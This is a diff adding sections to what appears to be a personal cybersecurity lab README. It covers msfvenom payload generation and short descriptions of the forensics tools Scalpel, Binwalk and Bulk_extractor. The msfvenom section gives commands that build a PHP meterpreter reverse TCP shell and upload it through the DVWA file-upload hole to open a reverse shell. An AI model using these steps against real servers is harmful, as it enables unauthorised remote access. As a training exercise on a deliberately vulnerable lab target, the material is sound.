@@ -724,6 +724,89 @@ It's useful for taking screenshots of web pages, including those with dynamic co
 ![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/2a065299-a513-4b39-9173-a67ab6253e7e)
 
 
+### **13. Social Engineering tools:**
+
+**_13.1 MSF payload generator_**
+
+* Msfvenom is a versatile command-line tool in the Metasploit Framework used for generating customized payloads and shellcode. 
+
+* It allows security professionals to create malicious executables or scripts tailored to exploit specific vulnerabilities. Msfvenom supports various output formats and platforms, enabling the creation of payloads suitable for diverse scenarios, such as remote code execution or privilege escalation during penetration testing and ethical hacking activities.
+
+* For this Demonstration, there is a file Upload Vulnerability in Metasploitable DVWA Server, we are going to create a custom payload and upload into the Server and gain meterpreter reverse tcp shell.
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/86919288-4512-41e0-8c33-8d49de67ba44)
+
+
+`msfvenom -l payloads` this command will list the total available payloads.
+
+
+Since the Complete DVWA Website is php format, we are going to use php meterpreter reverse tcp shell, the below command will generate payload.
+
+`msfvenom -p php/meterpreter/reverse_tcp lhost=10.11.137.237 lport=9000 > exploit.php`
+
+
+open `msfconsole` and use _exploit/multi/handler_
+
+open show options and set the `LHOST` and `LPORT`
+
+Set the Payload to payload/php/meterpreter/reverse_tcp by typing the command `set payload payload/php/meterpreter/reverse_tcp `
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/451e7114-bba9-4e18-8973-91ac561e0a7b)
+
+
+_Once the handler is running navigate to File Upload Vulnerability webpage and upload the payload, once uploaded location of the payload is displayed, Copy the location and type in the url in the search column to run the exploit._
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/416fc025-4155-43c0-a275-a8585f0dfde1)
+
+
+
+### **11. Forensics Tool**
+
+**_11.1 Scalpel_**
+
+
+* Scalpel is a file carving and data recovery tool used in forensics and data recovery. 
+
+* It works by identifying specific file headers and footers and carving out files based on these signatures from a larger data set, even if the file system structure is damaged or missing.
+
+* Scalpel is used in data recovery and forensics when the file system is damaged, corrupted, or missing.
+
+* It operates by scanning the raw data of a disk or disk image for specific file headers and footers, even if the file system information is unavailable.
+
+* Users can define their own file signatures or use predefined ones to recover specific file types like images, documents, etc.
+
+* Scalpel extracts these files and organizes them based on the identified file types.
+
+
+**_11.2 Binwalk_**
+
+* Binwalk is a tool used for analyzing and extracting firmware images, file systems, and various embedded file formats. 
+
+* It's particularly useful in identifying and extracting files or code embedded within other files, such as firmware images or binary executables.
+
+* Binwalk is commonly used in analyzing and extracting firmware images and embedded systems.
+
+* It scans files for known file signatures, compression, and encryption algorithms to identify embedded files or data
+
+* It supports various file formats like ZIP, JPEG, PNG, etc., and can search for common headers/signatures of these formats within other files.
+
+
+**_11.3 Bulk_extractor_**
+
+* Bulk_extractor is a forensic tool designed to extract valuable information such as email addresses, credit card numbers, and other kinds of information from digital media quickly. 
+
+
+* It scans through files and disk images to identify and extract specific data patterns without relying on file system structures.
+
+* Bulk_extractor is utilized for quickly scanning disk images or files to extract specific types of information.
+
+* It identifies and extracts various types of sensitive information like email addresses, credit card numbers, URLs, etc.
+
+*  It generates reports highlighting the discovered data patterns, making it easier for forensic investigators to locate relevant information.
+
+
 
 
 
